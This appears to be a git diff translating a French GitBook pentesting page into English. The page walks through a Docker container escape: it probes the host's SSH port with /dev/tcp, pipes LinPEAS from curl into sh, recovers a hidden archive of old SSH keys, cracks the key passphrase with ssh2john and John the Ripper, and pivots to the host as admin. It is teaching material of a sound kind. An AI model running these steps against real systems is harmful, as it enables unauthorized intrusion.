@@ -2,9 +2,9 @@
 icon: docker
 ---
 
-# Évasion Docker (clés SSH) - Élévation de privilèges Linux
+# Docker Escape (SSH Keys) - Linux Privilege Escalation
 
-Nous observons que nous sommes dans un conteneur et utilisons la commande pour trouver l'adresse du conteneur réel (192.168.150.1). Ensuite, nous vérifions si le port 22 est ouvert sur cette machine.
+We are inside a container and use the command to find the host-side container address (192.168.150.1). Then we check if port 22 is open on this machine.
 
 <figure><img src="../../.gitbook/assets/image (1991).png" alt=""><figcaption></figcaption></figure>
 
@@ -16,9 +16,9 @@ echo '' > /dev/tcp/192.168.150.1/22
 
 <figure><img src="../../.gitbook/assets/image (1998).png" alt=""><figcaption></figcaption></figure>
 
-### **Énumération du Système (**[**LINpeas**](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS)**):**
+### **System Enumeration (**[**LinPEAS**](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS)**):**
 
-Nous utilisons Linpeas pour la reconnaissance des privilèges:
+We use LinPEAS for privilege escalation enumeration:
 
 ```bash
 curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh
@@ -26,7 +26,7 @@ curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas
 
 <figure><img src="../../.gitbook/assets/image (1992).png" alt=""><figcaption></figcaption></figure>
 
-#### Nous repérons un dossier tgz inattendu dans le répertoire racine.
+##### We find an unexpected tgz folder in the root directory.
 
 <figure><img src="../../.gitbook/assets/image (1993).png" alt=""><figcaption></figcaption></figure>
 
@@ -37,21 +37,21 @@ mv .oldkeys.tgz oldkeys.tgz
 tar -xf oldkeys.tgz
 ```
 
-### **Crack de la Clé SSH Privée Protégée:**
+### **Protected Private SSH Key Crack:**
 
-#### Identification de la clé SSH privée
+### Private SSH key identification
 
-Nous identifions une paire de clés SSH publique et privée OpenSSH.
+We identify a pair of OpenSSH public and private SSH keys.
 
 <figure><img src="../../.gitbook/assets/image (1994).png" alt=""><figcaption></figcaption></figure>
 
-#### Crackage de la clé privée:
+### Private key cracking:
 
-* Nous observons que la clé privée est chiffrée
+* We observe that the private key is encrypted
 
 <figure><img src="../../.gitbook/assets/image (1995).png" alt=""><figcaption></figcaption></figure>
 
-* Nous utilisons **ssh2john.py** pour convertir le contenu du fichier en un hash:
+* We use **ssh2john.py** to convert file content into a hash:
 
 ```bash
 python2.7 /usr/share/john/ssh2john.py id_rsa
@@ -59,7 +59,7 @@ python2.7 /usr/share/john/ssh2john.py id_rsa
 
 <figure><img src="../../.gitbook/assets/image (1996).png" alt=""><figcaption></figcaption></figure>
 
-* Ensuite, nous utilisons John the Ripper pour casser le hash avec un fichier de mots de passe.
+* Then we use John the Ripper to break the hash with a password file.
 
 ```bash
 john -w:/usr/share/wordlists/rockyou.txt hash
@@ -67,15 +67,15 @@ john -w:/usr/share/wordlists/rockyou.txt hash
 
 <figure><img src="../../.gitbook/assets/image (1999).png" alt=""><figcaption></figcaption></figure>
 
-#### Accès en tant que root:
+### Access as root:
 
-Nous obtenons l'accès à la machine en tant que root.
+We get access to the machine as root.
 
 <figure><img src="../../.gitbook/assets/image (2000).png" alt=""><figcaption></figcaption></figure>
 
-### **Abus de la Confiance des Paires de Clés SSH pour Échapper du Conteneur:**
+### **Abusing SSH Key Trust to Escape the Container:**
 
-Nous tentons de migrer vers une autre machine en utilisant la configuration de known\_hosts dans le répertoire ssh du conteneur, ce qui nous permet de nous connecter à l'utilisateur admin sur la machine hôte.
+Use the `known_hosts` configuration in the container SSH directory to pivot to another machine, allowing us to connect to the admin user on the host machine.
 
 <figure><img src="../../.gitbook/assets/image (2001).png" alt=""><figcaption></figcaption></figure>
 
